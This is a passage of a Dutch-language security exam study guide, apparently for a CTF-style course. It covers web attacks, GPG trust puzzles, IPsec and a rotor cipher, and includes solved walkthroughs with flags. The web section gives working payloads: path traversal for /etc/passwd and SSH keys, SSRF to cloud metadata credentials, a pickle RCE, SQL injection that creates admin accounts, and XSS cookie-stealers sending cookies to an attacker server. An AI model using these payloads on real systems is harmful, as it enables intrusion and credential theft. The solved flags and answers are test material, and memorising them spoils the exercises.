+<li><b>Basis-test.</b> <code>?file=../../../../../../etc/passwd</code>. Zie je de inhoud van <code>/etc/passwd</code> (regels met <code>root:x:0:0</code>), dan lees je willekeurige bestanden. Stapel ruim meer <code>../</code> dan nodig — overtollige doen geen kwaad.</li>
+<li><b>Filter omzeilen.</b> Wordt <code>../</code> verwijderd? Probeer URL-encoding <code>%2e%2e%2f</code>, dubbele encoding <code>%252e%252e%252f</code>, of <code>....//</code> (na het strippen van één <code>../</code> blijft er weer <code>../</code> over). Verwacht de server een extensie? Hang er desnoods een nulbyte of een onschadelijk suffix achter.</li>
+<li><b>Haal de flag of secrets.</b> <code>/flag</code>, de broncode (<code>app.py</code> → hardcoded secrets/DB-pad), <code>/proc/self/environ</code> (env-variabelen), SSH-sleutels in <code>/root/.ssh/</code>.</li>
+</ol>
+<pre><code>?file=../../../../../../etc/passwd
+?file=..%2f..%2f..%2f..%2fflag                 # URL-encoded
+?file=....//....//....//flag                   # anti-strip truc
+?file=../../../../app.py                        # broncode → secrets lekken</code></pre>
+<p><b>Resultaat:</b> leesrechten op willekeurige serverbestanden → flag, broncode of credentials.</p></div>
+
+<div class="card"><h3>Variatie — SSRF (Server-Side Request Forgery), volledig uitgewerkt</h3>
+<p class="rec">Herken: een functie waarbij <b>de server zelf een URL ophaalt</b> die jij (deels) opgeeft — "importeer van URL", "webhook testen", "preview van link", een thumbnail-generator.</p>
+<ol class="steps">
+<li><b>Waarom het nuttig is:</b> het verzoek vertrekt vanaf de <i>server</i>, niet vanaf jou. Daardoor bereik je dingen die voor jou van buiten geblokkeerd zijn: <code>localhost</code>, interne services, en cloud-metadata.</li>
+<li><b>Bevestig dat de server echt verbindt.</b> Geef <code>http://JOUW_SERVER/</code> op en kijk of je listener een hit krijgt. Zo ja, dan kun je de doel-URL sturen.</li>
+<li><b>Richt op interne doelen.</b> <code>http://localhost/admin</code> of <code>http://127.0.0.1:8080/</code> om een intern-only admin-paneel te bereiken. In een cloud-opgave: <code>http://169.254.169.254/latest/meta-data/</code> (AWS-metadata) → vaak tijdelijke credentials.</li>
+<li><b>Filter omzeilen.</b> Wordt <code>localhost</code>/<code>127.0.0.1</code> geblokkeerd? Gebruik <code>http://127.1/</code>, <code>http://0.0.0.0/</code>, decimale IP (<code>http://2130706433/</code>), of een DNS-naam die naar 127.0.0.1 wijst. Soms helpt <code>http://localhost#@evil/</code> of een redirect die jij host.</li>
+</ol>
+<pre><code>?url=http://JOU/ping                 # bewijs dat de server verbindt
+?url=http://127.0.0.1/admin          # intern paneel
+?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/
+?url=http://2130706433/              # 127.0.0.1 als decimaal (filter-bypass)</code></pre>
+<p><b>Resultaat:</b> toegang tot interne endpoints/metadata die de flag of credentials teruggeven.</p></div>
+
+<div class="card"><h3>Variatie — Open redirect, volledig uitgewerkt</h3>
+<p class="rec">Herken: een parameter als <code>?next=</code>, <code>?redirect=</code>, <code>?url=</code>, <code>?return=</code> die bepaalt waar je na een actie (vaak login) heen gestuurd wordt.</p>
+<ol class="steps">
+<li><b>Test de redirect.</b> Zet er een externe URL in: <code>?next=https://evil.example/</code>. Word je zonder waarschuwing doorgestuurd, dan valideert de server het doel niet. <i>Waarom relevant:</i> op zich geen flag, maar het is de hefboom voor phishing, voor het stelen van een OAuth-token, of de laatste schakel in een keten (bv. een "admin bot" die je link volgt).</li>
+<li><b>Omzeil zwakke validatie.</b> Controleert de server alleen of de URL met de eigen host begint? <code>?next=https://eigen-host.evil.com</code> of <code>?next=//evil.example</code> (protocol-relatief) of <code>?next=/\evil.example</code>. Op een "moet met / beginnen"-check werkt <code>//evil.example</code> omdat de browser dat als externe host leest.</li>
+<li><b>Gebruik het in een keten.</b> Combineer met OAuth/SSO: stuur <code>redirect_uri</code> naar jouw domein en vang de <code>code</code>/<code>token</code> op die daarheen gestuurd wordt.</li>
+</ol>
+<pre><code>?next=https://JOU/steal
+?next=//JOU/steal                     # protocol-relatief, omzeilt "begint met /"-check
+?redirect_uri=https://JOU/cb          # OAuth-token naar jouw domein</code></pre>
+<p><b>Resultaat:</b> gecontroleerde doorverwijzing → token/sessie-diefstal of het voltooien van een phishing-/bot-keten.</p></div>
+
+<div class="card"><h3>Variatie — Insecure deserialization, volledig uitgewerkt</h3>
+<p class="rec">Herken: een cookie/veld dat een <b>geserialiseerd object</b> bevat — Python-pickle (base64 die begint met <code>gAS</code>/<code>gAJ</code>), PHP (<code>O:4:"User":...</code>), of Java (base64 die begint met <code>rO0</code>). De server deserialiseert het ongecontroleerd.</p>
+<ol class="steps">
+<li><b>Waarom gevaarlijk:</b> deserialiseren kan objecten <i>reconstrueren</i> en daarbij methodes als <code>__reduce__</code> (Python) of magic-methods (PHP <code>__wakeup</code>) uitvoeren. Een geprepareerd object = code-uitvoering bij het inladen.</li>
+<li><b>Identificeer het formaat.</b> Decodeer het base64-blob en kijk naar de eerste bytes (zie herken hierboven). Dat bepaalt de aanpak.</li>
+<li><b>Bouw een payload.</b> Python-pickle: een klasse met <code>__reduce__</code> die <code>(os.system,("cat /flag &gt; /tmp/f",))</code> teruggeeft; pickle dat en zet het in het veld. Java: gebruik <code>ysoserial</code> om een gadget-chain te genereren (<code>java -jar ysoserial.jar CommonsCollections1 'cmd' | base64</code>). PHP: construeer een object-string met de kwetsbare klasse.</li>
+<li><b>Stuur en oogst.</b> Zet de payload terug in het cookie/veld. Bij het deserialiseren voert de server jouw commando uit → flag.</li>
+</ol>
+<pre><code>import pickle, os, base64
+class E:
+    def __reduce__(self):
+        return (os.system, ("cat /flag &gt; /tmp/out &amp;&amp; chmod 666 /tmp/out",))
+print(base64.b64encode(pickle.dumps(E())).decode())   # in het cookie plakken</code></pre>
+<p><b>Resultaat:</b> commando-uitvoering op de server op het moment van deserialiseren → flag. Les: deserialiseer nooit onvertrouwde data.</p></div>
+
+<div class="card"><h3>Variatie — Stacked queries (meerdere SQL-statements), volledig uitgewerkt</h3>
+<p class="rec">Herken: een SQLi-punt (zie de SQL-kaart hierboven) waar de driver <b>meerdere statements</b> op één regel toelaat, gescheiden door <code>;</code>. Vooral bij een INSERT/UPDATE-endpoint of met bepaalde drivers.</p>
+<ol class="steps">
+<li><b>Waarom apart van UNION:</b> UNION leest alleen data. Met een stacked query voer je een <i>tweede, volledig eigen</i> statement uit — INSERT, UPDATE, een nieuwe admin aanmaken, of een procedure aanroepen. <i>Let op:</i> niet elke driver staat dit toe (MySQLi vaak niet, PostgreSQL/MSSQL/SQLite vaak wel).</li>
+<li><b>Bevestig.</b> Sluit het oorspronkelijke statement af en hang er één aan: <code>'; SELECT 1;-- -</code>. Geen fout maar ook geen zichtbaar verschil is normaal — de eerste query gedraagt zich gewoon.</li>
+<li><b>Gebruik het constructief i.p.v. destructief.</b> Maak jezelf admin of reset een wachtwoord in plaats van <code>DROP TABLE</code> (dat verwoest de opgave). Bijv. <code>'; UPDATE users SET role='admin' WHERE user='guest';-- -</code> of <code>'; INSERT INTO users VALUES('me','me','admin');-- -</code>.</li>
+<li><b>Log daarna in</b> met het account dat je net hebt gemaakt/opgewaardeerd → de flag op de admin-pagina.</li>
+</ol>
+<pre><code>x'; UPDATE users SET role='admin' WHERE user='guest';-- -
+x'; INSERT INTO users(user,pass,role) VALUES('me','me','admin');-- -
+# URL-geëncodeerd en met + voor spaties waar nodig</code></pre>
+<p class="w">Vermijd <code>DROP</code>/<code>DELETE</code> in een examen: je sloopt dan je eigen opgave. Maak of wijzig liever een account.</p></div>
+
+<div class="card"><h3>Variatie — Cross-Site Scripting (XSS), uitgewerkt</h3>
+<p class="rec">Herken: je input verschijnt terug in een HTML-pagina. Doel: JavaScript laten uitvoeren in de browser van een slachtoffer (bv. de admin) om zijn cookie/sessie te stelen.</p>
+<table><tr><th>Type</th><th>Waar</th><th>Payload</th></tr>
+<tr><td><b>Reflected</b></td><td>input direct terug in de response</td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td></tr>
+<tr><td><b>Stored</b></td><td>input opgeslagen (comment, profiel)</td><td>cookie-stealer (hieronder)</td></tr>
+<tr><td><b>DOM-based</b></td><td>client-side JS gebruikt <code>location</code>/<code>innerHTML</code></td><td><code>#&lt;img src=x onerror=...&gt;</code></td></tr>
+</table>
+<pre><code>&lt;script&gt;new Image().src="http://JOUW_SERVER/?c="+document.cookie&lt;/script&gt;
+&lt;img src=x onerror="fetch('http://JOUW_SERVER/?c='+document.cookie)"&gt;
+# filter omzeilen: &lt;sCrIpt&gt;, &lt;svg onload=...&gt;, event-handlers, HTML-entities</code></pre>
+<p class="tag">In CTF: zet een listener (<code>python3 -m http.server</code>), trigger de bot/admin om je payload te bekijken, lees de cookie uit je logs, gebruik die cookie om in /admin te geraken.</p></div>
+
+<div class="card"><h3>Variatie — Port knocking (volledig) <span class="pill net">Doorman</span></h3>
+<p class="rec">Herken: <code>/flag</code> geeft 403 "DROP"; er is een <code>knockd.conf</code> met <code>sequence</code> + timeouts.</p>
+<p>Lees de config: klop de poorten in volgorde binnen <code>seq_timeout</code>, vraag dan <code>/flag</code> binnen <code>cmd_timeout</code>. Volgorde/timing fout ⇒ reset.</p>
+<pre><code>for p in 9001 9002 9003; do curl -s http://host/knock/$p; done
+curl -s http://host/flag            # METEEN na de laatste knock</code></pre>
+<p class="tag">Variant: UDP i.p.v. TCP knocks (<code>nc -u</code>), of een "one-time"-sequence die per keer wisselt (lees de config), of een langere sequence — gewoon de config volgen.</p></div>
+
+<div class="card"><h3>OpenPGP / Web of Trust (volledig) <span class="pill solved">Web of Trust</span></h3>
+<p class="rec">Herken: <code>.asc</code>/<code>.gpg</code>-bestanden, keyring, "trust", "fingerprint", "signature graph".</p>
+<p>Vertrouwen is <b>transitief via geldige handtekeningen</b> vanaf één root. Namen zijn géén bewijs — een key met naam "Backup" kan een afleider zijn.</p>
+<ol class="steps">
+<li>Importeer root + alle keys in een schone keyring (<code>GNUPGHOME=$(mktemp -d)</code>). Controleer de root-fingerprint.</li>
+<li><code>gpg --check-sigs --with-colons</code>: lees per key welke <b>andere</b> key hem tekende (de <code>sig</code>-regel met een afwijkende signer-fingerprint, type <code>10x</code> = certificering).</li>
+<li>Bouw de keten vanaf de root. In de echte opgave: Root → Level1 → Level2 → <b>Level3 Reviewer</b>; de rest (Backup/Events/Legacy/Mirror) vormt een losse cyclus, niet bereikbaar vanaf de root.</li>
+<li>De key aan het eind (keyid 221814FD5B868FC9) heeft zijn secret key in <code>vault-03.asc</code>; de message is naar zijn subkey versleuteld.</li>
+<li>Importeer die vault en decrypt.</li>
+</ol>
+<pre><code>export GNUPGHOME=$(mktemp -d); chmod 700 $GNUPGHOME
+gpg --import root.asc keys/*.asc
+gpg --check-sigs --with-colons | grep '^sig'          # volg signer-fingerprints
+gpg --list-packets message.asc | grep keyid           # naar welke (sub)keyid?
+for v in secrets/vault-*.asc; do echo $v; gpg --list-packets $v|grep keyid; done
+gpg --batch --import secrets/vault-03.asc
+gpg --batch --pinentry-mode loopback --decrypt message.asc</code></pre>
+<p><b>Echte flag: <span class="flag">cns{w0t_1s_4_ch41n_n0t_4_w3b}</span></b>.</p></div>
+
+<div class="card"><h3>Detached signatures — integriteit per bestand (volledig) <span class="pill solved">Tampered Attachment</span></h3>
+<p class="rec">Herken: losse <code>.sig</code>-bestanden naast data, "one was modified afterwards", "integrity is per-artifact".</p>
+<p>Een geldige handtekening over de <i>notice</i> zegt niets over de bijlagen. Verifieer elke <code>.sig</code> apart; gebruik alleen "Good signature"-delen; concateneer hun <code>FLAG_PARTn</code> op nummer.</p>
+<pre><code>gpg --import archivist.asc
+for n in 1 2 3; do gpg --verify attachments/part$n.txt.sig attachments/part$n.txt; done
+# part1 Good -&gt; FLAG_PART1=cns{S1gned_ ; part2 Good -&gt; 4tt4chm3nts_4r3_s4f3} ; part3 BAD -&gt; weg
+# tip scripting: gpg --status-fd 1 --verify ... | grep GOODSIG/BADSIG</code></pre>
+<p><b>Echte flag: <span class="flag">cns{S1gned_4tt4chm3nts_4r3_s4f3}</span></b> (part 3 had een BAD signature).</p></div>
+
+<div class="card"><h3>IPsec — AH, ESP, IKE (theorie, uitgebreid)</h3>
+<p>IPsec beveiligt op IP-laag (onder TCP/HTTP). Twee protocollen, twee modes, een sleuteluitwisseling, en "SA"-databases.</p>
+<table><tr><th>Begrip</th><th>Betekenis</th></tr>
+<tr><td><b>AH</b></td><td>Authentication Header: integriteit + authenticatie (ook van de IP-header), <b>geen</b> vertrouwelijkheid; breekt door NAT</td></tr>
+<tr><td><b>ESP</b></td><td>Encapsulating Security Payload: encryptie + optioneel integriteit van de payload</td></tr>
+<tr><td><b>Transport mode</b></td><td>enkel de payload beveiligd, originele IP-header blijft (host-naar-host)</td></tr>
+<tr><td><b>Tunnel mode</b></td><td>hele pakket in een nieuw IP-pakket (VPN, gateway-naar-gateway)</td></tr>
+<tr><td><b>IKE/ISAKMP</b></td><td>onderhandelt sleutels (DH) + zet SA's op. Phase 1: beveilig kanaal (main/aggressive mode); Phase 2: de IPsec-SA</td></tr>
+<tr><td><b>SPI</b></td><td>Security Parameters Index: identificeert een specifieke SA in een pakket</td></tr>
+<tr><td><b>SA / SAD / SPD</b></td><td>Security Association (de afspraken); SA-database; Security Policy Database (wat moet beveiligd)</td></tr>
+</table>
+<p><b>Mogelijke opgave-varianten (elk herkenbaar):</b></p>
+<ul>
+<li><b>AH vs ESP kiezen:</b> "need confidentiality" → ESP; "only integrity, also of header" → AH.</li>
+<li><b>Transport vs tunnel herkennen</b> aan het aantal IP-headers in een capture.</li>
+<li><b>IKE aggressive mode PSK-hash offline kraken</b> (de PSK-hash wordt in aggressive mode in de clear verstuurd) → <code>ike-scan</code> + <code>psk-crack</code>.</li>
+<li><b>Replay via sequence numbers:</b> IPsec heeft anti-replay; uitgeschakeld ⇒ pakketten herhalen.</li>
+</ul></div>
+
+<div class="card"><h3>Firewalls, DDoS & S/MIME (theorie)</h3>
+<ul>
+<li><b>4 firewall-types:</b> (1) <b>packet filter</b> (per pakket, stateless, kijkt naar IP/poort), (2) <b>stateful inspection</b> (houdt verbindingsstatus bij), (3) <b>application-level gateway/proxy</b> (begrijpt het protocol, bv. HTTP-proxy), (4) <b>circuit-level gateway</b> (bv. SOCKS, op TCP-sessieniveau).</li>
+<li><b>DDoS, 2 types:</b> <b>bandwidth/volumetric</b> (de pijp verstoppen: UDP/ICMP-flood, DNS/NTP-amplificatie) en <b>resource/protocol</b> (staat uitputten: SYN-flood). Verweer: rate-limiting, SYN-cookies, filtering, scrubbing/CDN.</li>
+<li><b>S/MIME vs PGP:</b> beide tekenen/versleutelen e-mail. S/MIME gebruikt <b>X.509-certificaten + CA-hiërarchie</b> (zoals TLS); PGP gebruikt het <b>Web of Trust</b>. Opgave-variant: dezelfde signature-/trust-logica maar met X.509 i.p.v. PGP-keys — verifieer de certificaatketen tot een vertrouwde CA.</li>
+</ul></div>
+<div class="card"><h3>IPsec anti-replay window (uit de slides)</h3>
+<p>Elk ESP/AH-pakket draagt een oplopend <b>sequence number</b>. De ontvanger houdt een <b>schuifvenster</b> bij (bv. 64 pakketten):</p>
+<ul>
+<li>Pakket rechts van het venster (hoger dan gezien) → aanvaarden, venster opschuiven.</li>
+<li>Pakket binnen het venster en nog niet gezien → aanvaarden, markeer als gezien.</li>
+<li>Pakket <b>links</b> van het venster, of al gezien, of authenticatie faalt → <b>verwerpen</b> (dat is de replay-bescherming).</li>
+</ul>
+<p class="tag">Opgave-variant: replay is mogelijk als anti-replay uitstaat of het venster te klein is.</p></div>
+<div class="card"><h3>SSH port forwarding (uit de slides)</h3>
+<ul>
+<li><b>Local forwarding</b> (<code>ssh -L 8080:intern:80 jump</code>): jouw lokale poort 8080 tunnelt via de SSH-server naar <code>intern:80</code>. Gebruik: bereik een dienst achter de jump host.</li>
+<li><b>Remote forwarding</b> (<code>ssh -R 9000:localhost:3000 server</code>): een poort op de <b>server</b> tunnelt terug naar jouw machine. Gebruik: stel jouw lokale dienst bloot via de server.</li>
+<li><b>Dynamic</b> (<code>-D</code>): SOCKS-proxy.</li>
+</ul>
+<p class="tag">In een opgave: een dienst die alleen "van binnen" bereikbaar is → gebruik local forwarding via een host waar je SSH-toegang op hebt. Conceptueel verwant aan port knocking/SSRF (binnen zien te geraken).</p></div>
+<div class="card"><h3>Firewalls — plaatsing & DMZ; OWASP Top 10 (uit de slides)</h3>
+<p><b>DMZ (demilitarized zone):</b> publiek bereikbare servers (web, mail) staan in een apart netwerksegment tussen een buitenste en binnenste firewall, zodat een gecompromitteerde publieke server niet meteen bij het interne netwerk kan. (De 4 firewall-types staan in de hoofd-T9-kaart.)</p>
+<p><b>OWASP Top 10</b> — het "menu" van webkwetsbaarheden dat de cursus gebruikt; herken welke van toepassing is:</p>
+<ol>
+<li>Broken Access Control (IDOR, privesc — T8)</li>
+<li>Cryptographic Failures (zwakke/geen encryptie — T1–T6)</li>
+<li>Injection (SQLi, command, LDAP — T9)</li>
+<li>Insecure Design</li>
+<li>Security Misconfiguration (default creds, verbose errors)</li>
+<li>Vulnerable &amp; Outdated Components (bekende CVE's — check <code>Server:</code>-header)</li>
+<li>Identification &amp; Authentication Failures (zwakke sessie/JWT — T4)</li>
+<li>Software &amp; Data Integrity Failures (insecure deserialization)</li>
+<li>Security Logging &amp; Monitoring Failures</li>
+<li>Server-Side Request Forgery (SSRF — T9)</li>
+</ol></div>
+<div class="card"><h3>XSS — stored vs reflected (slide-detail: Samy worm)</h3>
+<p>De slides gebruiken de <b>MySpace Samy worm</b> als voorbeeld van <b>stored XSS</b>: opgeslagen JavaScript dat zichzelf verspreidde naar elke profielbezoeker. Kernles: <b>stored</b> XSS zit opgeslagen op de server en treft iedereen die de pagina bekijkt; <b>reflected</b> XSS zit in een link/parameter en treft wie op die specifieke link klikt. Preventie: output-encoding + Content-Security-Policy + input-validatie. Exploit-payloads en cookie-stealer staan in de hoofd-T9-XSS-kaart.</p></div>
+</section>
+<!-- ===== ROTOR / ENIGMA ===== -->
+<section class="topic" id="trotor" data-title="Rotor/Enigma-machines">
+<h2>Custom rotor-/machine-cijfers ("My First Enigma Machine")</h2>
+
+<div class="card"><h3>Herkenning + de kernidee</h3>
+<p class="rec">Herken: de opgave beschrijft in woorden een EIGEN, volledig custom "machine" (géén opzoekbare cipher) met alfabetten/rotoren die na elke letter <b>roteren</b>, waarbij een volgende rotor pas draait als de vorige een volledige cyclus maakte (odometer-mechanisme). Dit kan je nergens opzoeken — je moet het zelf simuleren. Precies het "net niet op te zoeken"-type dat de docent bedoelt.</p>
+<p><b>De sleutel tot dit type opgave</b> (zuivere rotor-machine, zonder reflector/plugboard):</p>
+<ol class="steps">
+<li>De rotatie van elke rotor hangt <b>enkel af van hoeveel letters al verwerkt zijn</b> — niet van de inhoud. Dus je kunt de rotor-standen voor elke positie <b>voorberekenen</b>.</li>
+<li>Elke stap is een <b>substitutie (permutatie)</b>, en permutaties zijn altijd omkeerbaar met <code>.index()</code> i.p.v. <code>rotor[index]</code>.</li>
+<li><b>Decrypteren = de pijplijn in omgekeerde volgorde</b> doorlopen, met <code>.index()</code> i.p.v. direct indexeren, bij elke rotor.</li>
+</ol></div>
+
+<div class="card"><h3>Sjabloon + werkwijze (BELANGRIJK: eerst encrypt() testen)</h3>
+<p class="w">Let op: de exacte conventie (rotatierichting, wanneer de volgende rotor stapt, of niet-letters meetellen, startposities, substitutierichting) verschilt per opgave. Daarom is er géén universele "druk op knop"-oplossing. Het sjabloon hieronder is de juiste <b>structuur</b>; je moet <code>encrypt()</code> aanpassen tot het de kleine voorbeeld-input uit de opgave reproduceert, en pas dán <code>decrypt()</code> vertrouwen.</p>
+<p>Bekend voorbeeld uit het cursusmateriaal (één specifieke machine met 3 rotoren <code>MACHINEBDFGJKLOPQRSTUVWXYZ</code>, <code>ORBITACDEFGHJKLMNPQSUVWXYZ</code>, <code>CIPHERABDFGJKLMNOQSTUVWXYZ</code>): de ciphertext <code>HKV{BSBU-B-SJYZNNB-DNFW-IXH-YTA-RPL-RTXOLWFQ}</code> hoort te ontsleutelen naar <span class="flag">CNS{JOHN-F-KENNEDY-SAID-ICH-BIN-EIN-BERLINER}</span>. Gebruik dat paar om je <code>encrypt()</code> te ijken: pas de vlaggen (richting, stap-ritme, startpositie, of niet-letters meetellen) aan tot jouw <code>encrypt(plaintext)==ciphertext</code>. De download <code>rotor_solver.py</code> doet dit met een ingebouwde zelf-test (en een <code>crib_brute()</code> die gangbare conventies aftast).</p>
+<pre><code>ALPHA = "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+R = ["MACHINEBDFGJKLOPQRSTUVWXYZ",
+     "ORBITACDEFGHJKLMNPQSUVWXYZ",
+     "CIPHERABDFGJKLMNOQSTUVWXYZ"]
+
+def rotor_state(rotors, steps):            # standen voorberekenen op positie 'steps'
+    out = []
+    for i, r in enumerate(rotors):
+        turns = steps // (26**i)           # odometer: rotor i draait elke 26^i letters
+        out.append(r[turns % 26:] + r[:turns % 26])
+    return out
+
+def decrypt(ct, rotors):
+    res = []; letter_idx = 0
+    for ch in ct:
+        if ch not in ALPHA:                # niet-letters: niet substitueren
+            res.append(ch); continue        #   (lees opgave: tellen ze mee voor rotatie?)
+        st = rotor_state(rotors, letter_idx)
+        x = ch
+        for r in reversed(st):             # DECRYPT: omgekeerde volgorde + .index()
+            x = ALPHA[r.index(x)]
+        res.append(x); letter_idx += 1
+    return "".join(res)
+
+print(decrypt("HKV{BSBU-B-SJYZNNB-DNFW-IXH-YTA-RPL-RTXOLWFQ}", R))</code></pre>
+<p class="tag">Voor <code>encrypt()</code>: zelfde maar <code>x = r[ALPHA.index(x)]</code> in <b>voorwaartse</b> rotor-volgorde. Schrijf ALTIJD eerst <code>encrypt()</code> exact zoals de opgave, test met het meegegeven voorbeeldje, en bouw dan <code>decrypt()</code> als exact spiegelbeeld.</p></div>
+
+<div class="card"><h3>Varianten die de docent kan geven (elk met aanpassing)</h3>
+<table><tr><th>Variant</th><th>Wat verandert</th><th>Hoe aanpassen</th></tr>
+<tr><td><b>A — niet-letters tellen mee voor rotatie</b></td><td><code>-</code>/<code>{</code>/spaties draaien de rotor ook (maar worden niet vervangen)</td><td>verhoog <code>letter_idx</code> ook voor niet-letters; behoud enkel de substitutie-skip</td></tr>
+<tr><td><b>B — reflector</b> (echte Enigma)</td><td>signaal gaat heen ÉN terug (R1→R2→R3→reflector→R3→R2→R1)</td><td>reflector = zelf-inverse permutatie; toepassen na de laatste rotor, dan terug met dezelfde (al-geroteerde) staat. NB: met reflector is encrypt = decrypt</td></tr>
+<tr><td><b>C — ander rotatie-ritme / notch</b></td><td>rotor schakelt niet na 26 maar na een ander aantal, of op een "notch"-letter</td><td>pas <code>26**i</code> aan naar het genoemde getal; zoek in de tekst naar een concreet getal/letter</td></tr>
+<tr><td><b>D — plugboard</b></td><td>vaste letter-swap vóór/na de rotoren (A↔Q…)</td><td>dict toepassen vóór en ná de rotor-pijplijn</td></tr>
+<tr><td><b>E — niet-nul startposities</b></td><td>"rotors started at 5,2,9"</td><td>roteer elk rotor-alfabet dat aantal keer vooraf (voeg de startoffset toe aan <code>turns</code>)</td></tr>
+<tr><td><b>F — meer/minder rotoren, andere richting</b></td><td>aantal rotoren vrij; rotatie naar rechts i.p.v. links</td><td>rechts: <code>r[-k:]+r[:-k]</code> i.p.v. <code>r[k:]+r[:k]</code></td></tr>
+<tr><td><b>G — data-afhankelijke rotatie</b></td><td>rotatie hangt af van de ingevoerde letter zelf</td><td>je kunt NIET vooraf alle standen berekenen; werk letter per letter vanaf het begin, gebruik known-plaintext om het patroon te vinden</td></tr>
+</table></div>
+
+<div class="card"><h3>Caesar/Vigenère/substitutie vallen hier soms onder</h3>
+<p>Als de "machine" in feite een vaste shift of herhalend sleutelwoord is, is het gewoon Caesar/Vigenère (zie T1). Test dat eerst: is er maar één rotor zonder rotatie → Caesar; roteert er niets maar herhaalt het patroon → Vigenère.</p></div>
+</section>
+
+<!-- ================= WALKTHROUGHS ================= -->
+<section class="topic" id="twalk" data-title="★ Walkthroughs (opgelost)">
+<h2>★ Volledig opgeloste advanced-opgaves (met echte flags)</h2>
+<p class="tag">Deze vijf (+ bonus) zijn offline opgelost. De scripts draaien met <code>pip install pycryptodome scapy sympy</code> en <code>gpg</code>. Flags staan erbij zodat je de methode kunt volgen en herkennen.</p>
+
+<div class="card"><h3>1 · Tampered Attachment → <span class="flag">cns{S1gned_4tt4chm3nts_4r3_s4f3}</span></h3>
+<p>Verifieer elke detached signature; alleen de delen met "Good signature" tellen. Concateneer hun <code>FLAG_PARTn</code> op nummer.</p>
+<pre><code>gpg --import archivist.asc
+for n in 1 2 3; do gpg --verify attachments/part$n.txt.sig attachments/part$n.txt; done
+# part1: Good  -&gt; FLAG_PART1=cns{S1gned_
+# part2: Good  -&gt; FLAG_PART2=4tt4chm3nts_4r3_s4f3}
+# part3: BAD   -&gt; weggooien
+# =&gt; cns{S1gned_4tt4chm3nts_4r3_s4f3}</code></pre>
+<p class="tag">Les: een geldige handtekening over de <i>notice</i> zegt niets over de bijlagen — integriteit is per artefact.</p></div>
+
+<div class="card"><h3>2 · Web of Trust → <span class="flag">cns{w0t_1s_4_ch41n_n0t_4_w3b}</span></h3>
+<p>Loop de signature-graph vanaf de root; namen zijn geen bewijs.</p>
+<ol class="steps">
+<li>Importeer root + alle keys in een schone keyring. Controleer de root-fingerprint.</li>
+<li><code>gpg --check-sigs --with-colons</code> → lees per sleutel welke <b>andere</b> sleutel hem tekende (de <code>sig</code>-regel met een andere signer-fingerprint, type <code>10x</code> = certificering).</li>
+<li>Bouw de keten vanaf de root: Root → Level 1 → Level 2 → <b>Level 3 Reviewer</b>. De andere sleutels vormen een losse cyclus (Backup/Events/Legacy/Mirror) die NIET vanaf de root bereikbaar is — afleiders.</li>
+<li>De sleutel aan het eind is <code>Level 3 Reviewer</code> (keyid 221814FD5B868FC9). Zijn secret key zit in <code>vault-03.asc</code>; de message is versleuteld naar zijn subkey.</li>
+<li>Importeer vault-03 en decrypt.</li>
+</ol>
+<pre><code>export GNUPGHOME=$(mktemp -d); chmod 700 $GNUPGHOME
+gpg --import root.asc keys/*.asc
+gpg --check-sigs --with-colons | grep '^sig'        # volg de signer-fingerprints
+gpg --list-packets message.asc | grep keyid         # naar welke (sub)keyid
+# match keyid -&gt; vault:
+for v in secrets/vault-*.asc; do echo $v; gpg --list-packets $v|grep keyid; done
+gpg --batch --import secrets/vault-03.asc
+gpg --batch --pinentry-mode loopback --decrypt message.asc</code></pre></div>
+
+<div class="card"><h3>3 · WPA2 Handshake → passphrase <span class="flag">handshake2026</span>, flag <span class="flag">cns{0ffl1n3_h4ndsh4k3_cr4ck3d}</span></h3>
+<details><summary>Volledig Python-script (handshake kraken + CCMP-decryptie)</summary>
+<pre><code>import hmac, hashlib
+from scapy.all import rdpcap, EAPOL, Dot11
+from Crypto.Cipher import AES
+from Crypto.Util import Counter
+pk=rdpcap("handshake.pcap"); ssid=b"cns-lab"
+AP=bytes.fromhex("02dd8fdbecc7"); STA=bytes.fromhex("027382da9630")
+# --- 1) extraheer ANonce (M1), SNonce+MIC (M2) uit de EAPOL-key frames ---
+ki=lambda r:int.from_bytes(r[5:7],"big")      # key-info veld
+an=sn=m2=None
+for p in pk:
+    if not p.haslayer(EAPOL): continue
+    raw=bytes(p.getlayer(EAPOL)); k=ki(raw); nonce=raw[17:49]
+    if (k&amp;0x80) and not (k&amp;0x100) and an is None: an=nonce                 # M1: ACK, geen MIC
+    elif (k&amp;0x100) and not (k&amp;0x80) and m2 is None: sn=nonce; m2=raw        # M2: MIC, geen ACK
+mic=m2[81:97]; m2z=m2[:81]+b"\x00"*16+m2[97:]               # MIC-veld op 0
+# --- 2) PRF + MIC-check per passphrase (de "oracle") ---
+def prf512(pmk,A,B):
+    R=b""; i=0
+    while len(R)&lt;64: R+=hmac.new(pmk,A+b"\x00"+B+bytes([i]),hashlib.sha1).digest(); i+=1
+    return R[:64]
+B=min(AP,STA)+max(AP,STA)+min(an,sn)+max(an,sn)
+for line in open("handshake_wordlist.txt","rb"):
+    pw=line.strip()
+    pmk=hashlib.pbkdf2_hmac("sha1",pw,ssid,4096,32)          # PMK
+    ptk=prf512(pmk,b"Pairwise key expansion",B); kck=ptk[:16]
+    if hmac.new(kck,m2z,hashlib.sha1).digest()[:16]==mic:    # MIC matcht =&gt; juist
+        TK=ptk[32:48]; print("passphrase",pw); break
+# --- 3) CCMP-decryptie van de dataframes, reassembleer de HTTP-response ---
+def dec(mpdu):
+    a2=mpdu[10:16]; ccmp=mpdu[24:32]
+    pn=bytes([ccmp[0],ccmp[1],ccmp[4],ccmp[5],ccmp[6],ccmp[7]])   # PN
+    nonce=bytes([0])+a2+pn
+    return AES.new(TK,AES.MODE_CCM,nonce=nonce,mac_len=8).decrypt(mpdu[32:-8])
+import re; blob=b""
+for p in pk:
+    d=p.getlayer(Dot11)
+    if d and d.type==2 and (d.FCfield&amp;0x40):
+        pt=dec(bytes(d))
+        if pt[:6]==b"\xaa\xaa\x03\x00\x00\x00": blob+=pt[8:]   # na LLC/SNAP
+print(re.search(rb"cns\{[^}]*\}",blob).group())</code></pre></details>
+<p class="tag">In Wireshark kan dit ook grafisch: Preferences → IEEE 802.11 → Decryption key <code>handshake2026:cns-lab</code> → Follow HTTP Stream.</p></div>
+
+<div class="card"><h3>4 · "S"SH (32-bit DH) → <span class="flag">cns{weak_ssh_ephemeral_exponent_509ef1}</span></h3>
+<details><summary>Volledig Python-script (BSGS + sessiesleutels + aes-ctr)</summary>
+<pre><code>import struct, hmac, hashlib
+from scapy.all import rdpcap, TCP, Raw
+from Crypto.Cipher import AES; from Crypto.Util import Counter
+from math import isqrt
